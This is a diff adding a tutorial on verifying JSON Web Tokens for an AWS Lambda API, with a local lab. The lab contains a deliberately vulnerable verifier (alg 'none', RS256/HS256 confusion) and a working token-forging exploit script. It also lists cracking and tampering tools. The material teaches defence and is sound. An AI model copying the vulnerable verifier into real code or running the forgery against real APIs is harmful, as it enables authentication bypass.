@@ -1,0 +1,249 @@
+---
+title: 'JSON Web Tokens (JWT): Trust, but Verify'
+series: Cloud App Security
+seriesSlug: cloud-app-security
+chapter: Federation and tokens
+order: 4
+level: Intermediate
+summary: 'Verify JWTs correctly and exploit alg none and algorithm confusion in a local lab.'
+date: '2027-01-25'
+tier: free
+tags:
+  - authentication
+  - jwt
+  - api-security
+  - aws-lambda
+  - cryptography
+draft: true
+---
+
+## Background: how we got here
+
+**What came before:** OIDC delivers identity as a token. Classic web apps instead kept a session on the server and gave the browser a random ID.
+
+**Why it wasn't enough:**
+
+- Every API would need to reach the shared session store.
+- SAML assertions are self-contained, but XML is heavy for HTTP headers.
+
+**What this adds:** a compact, signed JSON format that any service can verify with a public key.
+
+**What it leaves open:** a token is hard to revoke, and anyone who steals it can use it. Where the browser keeps it matters.
+
+```mermaid
+flowchart TD
+    N0["OIDC"] --> N1["JWT"] --> N2["Sessions and BFF"]
+    style N1 stroke-width:4px
+```
+
+## The basics
+
+```mermaid
+flowchart LR
+    I[IdP signs with private key] -->|JWT| C[Client]
+    C -->|Bearer JWT| A[API]
+    I -.->|publishes JWKS| A
+    A --> V{Signature and claims valid?}
+    V -->|Yes| Z[Authorize request]
+    V -->|No| X[401]
+```
+
+A signed JWT has three Base64URL parts: `header.payload.signature`.
+
+```json
+{ "alg": "RS256", "kid": "abc123" }
+{ "iss": "https://cognito-idp.../us-west-2_XXXX", "sub": "1f2e...",
+  "client_id": "4h5j...", "token_use": "access", "exp": 1798300000 }
+```
+
+**Signed is not encrypted.** Anyone holding the token can read it, so never put secrets in it.
+
+| Algorithm | Keys | Use when |
+|---|---|---|
+| HS256 | One shared secret | Issuer and verifier are the same trusted service |
+| RS256 / ES256 | Private signs, public verifies | Many services verify (normal for OIDC) |
+
+Public keys are published as a **JWKS**; the `kid` header selects one.
+
+A verifier must check: signature, an allow-listed algorithm, `iss`, audience (`aud`, or `client_id` for Cognito access tokens), `exp`, and token type (`token_use`). Then it must still **authorize** the request.
+
+## Developer: build it
+
+Add this under `Resources` in the Part 3 template:
+
+```yaml
+  Api:
+    Type: AWS::Serverless::Function
+    Properties:
+      CodeUri: api/
+      Handler: index.handler
+      Runtime: nodejs24.x
+      Environment:
+        Variables:
+          USER_POOL_ID: !Ref UserPool
+          CLIENT_ID: !Ref AppClient
+      FunctionUrlConfig:
+        AuthType: NONE   # public URL; the code verifies the JWT
+```
+
+And under `Outputs`:
+
+```yaml
+  ApiUrl:
+    Value: !GetAtt ApiUrl.FunctionUrl
+```
+
+```bash
+mkdir api && cd api && npm init -y && npm install aws-jwt-verify && cd ..
+```
+
+`api/index.mjs`:
+
+```js
+import { CognitoJwtVerifier } from 'aws-jwt-verify';
+
+const verifier = CognitoJwtVerifier.create({
+  userPoolId: process.env.USER_POOL_ID,
+  clientId: process.env.CLIENT_ID,
+  tokenUse: 'access', // rejects ID tokens
+});
+
+const reply = (statusCode, body) => ({
+  statusCode,
+  headers: { 'content-type': 'application/json' },
+  body: JSON.stringify(body),
+});
+
+export const handler = async (event) => {
+  const [scheme, token] = (event.headers.authorization ?? '').split(' ');
+  if (scheme !== 'Bearer' || !token) return reply(401, { error: 'unauthorized' });
+
+  let claims;
+  try {
+    claims = await verifier.verify(token);
+  } catch {
+    return reply(401, { error: 'unauthorized' });
+  }
+
+  if (event.rawPath === '/me') return reply(200, { sub: claims.sub });
+
+  if (event.rawPath === '/admin') {
+    if (!claims['cognito:groups']?.includes('admin'))
+      return reply(403, { error: 'forbidden' });
+    return reply(200, { secret: 'admin data' });
+  }
+  return reply(404, { error: 'not found' });
+};
+```
+
+```bash
+sam build && sam deploy
+curl -H "Authorization: Bearer $ACCESS_TOKEN" "<ApiUrl>me"
+```
+
+A public function URL can be hit by anyone, and unauthenticated traffic still invokes (and can bill) your function. Set a budget alert. For production, consider API Gateway with a JWT authorizer, throttling and WAF.
+
+## Security: break it
+
+### Vulnerable lab (run locally only)
+
+`vuln.mjs` contains two classic bugs.
+
+```js
+import http from 'node:http';
+import crypto from 'node:crypto';
+
+const { publicKey, privateKey } = crypto.generateKeyPairSync('rsa', {
+  modulusLength: 2048,
+  publicKeyEncoding: { type: 'spki', format: 'pem' },
+  privateKeyEncoding: { type: 'pkcs8', format: 'pem' },
+});
+const dec = (s) => JSON.parse(Buffer.from(s, 'base64url'));
+
+function badVerify(token) {
+  const [h, p, sig] = token.split('.');
+  const { alg } = dec(h);           // BUG: the attacker picks the algorithm
+  if (alg === 'none') return dec(p); // BUG 1: unsigned tokens accepted
+  if (alg === 'HS256') {             // BUG 2: public key used as HMAC secret
+    const mac = crypto.createHmac('sha256', publicKey)
+      .update(`${h}.${p}`).digest('base64url');
+    if (mac === sig) return dec(p);
+  }
+  if (alg === 'RS256' && crypto.verify('sha256', Buffer.from(`${h}.${p}`),
+      publicKey, Buffer.from(sig, 'base64url'))) return dec(p);
+  throw new Error('bad token');
+}
+
+http.createServer((req, res) => {
+  if (req.url === '/key') return res.end(publicKey);
+  try {
+    const c = badVerify((req.headers.authorization ?? '').slice(7));
+    res.writeHead(c.role === 'admin' ? 200 : 403).end(JSON.stringify(c));
+  } catch { res.writeHead(401).end(); }
+}).listen(4000, '127.0.0.1');
+```
+
+### Exploit it (`forge.mjs`)
+
+```js
+import crypto from 'node:crypto';
+
+const enc = (o) => Buffer.from(JSON.stringify(o)).toString('base64url');
+const base = 'http://127.0.0.1:4000';
+const pub = await (await fetch(`${base}/key`)).text();
+const body = enc({ sub: 'attacker', role: 'admin' });
+
+const none = `${enc({ alg: 'none' })}.${body}.`;
+const input = `${enc({ alg: 'HS256' })}.${body}`;
+const confused = `${input}.` +
+  crypto.createHmac('sha256', pub).update(input).digest('base64url');
+
+for (const [name, t] of Object.entries({ none, confused })) {
+  const r = await fetch(base, { headers: { authorization: `Bearer ${t}` } });
+  console.log(name, r.status);
+}
+```
+
+Both print `200`. Now send the same forged tokens to your Lambda `/admin`; both should return `401`.
+
+**The fix:** use a maintained library and pin the accepted algorithm on the server. Never let the token header decide how it is verified.
+
+### More tests for real APIs
+
+| Test | Expected |
+|---|---|
+| Edit a claim, keep the signature | 401 |
+| Expired token | 401 |
+| ID token sent as access token | 401 |
+| Token from another pool or client | 401 |
+| `kid`, `jku` or `x5u` pointing to attacker input | Ignored or rejected |
+| Normal user calls `/admin` | 403 |
+| Token reused after logout | See below |
+
+### The revocation gap
+
+Local signature verification does not ask the IdP whether a token was revoked. Run a global sign-out, then call `/me` with the old access token. It will keep working until `exp`. Mitigate with short lifetimes, and use a server-side check or deny list for high-risk actions.
+
+### Tools
+
+- **jwt_tool**: automated JWT tampering tests.
+- **Burp JWT Editor**: modify and re-sign tokens in Burp.
+- **hashcat** (mode 16500): audit the strength of your own HS256 secrets.
+- **Semgrep**: find decode-without-verify code in CI.
+
+Avoid pasting production tokens into online decoders.
+
+## Hardening checklist
+
+- [ ] Algorithm allow-list, library verification
+- [ ] Issuer, audience/client, expiry and token type checked
+- [ ] Authorization on every route and every object
+- [ ] Short-lived access tokens
+- [ ] Tokens never logged
+- [ ] Negative tests (forged, expired, wrong type) in CI
+
+Further reading: RFC 7519 (JWT) and RFC 8725 (JWT Best Current Practices).
+
+---
+
+**Next:** [Part 5: Sessions and BFF](/tutorials/cloud-app-security/05-sessions-bff)
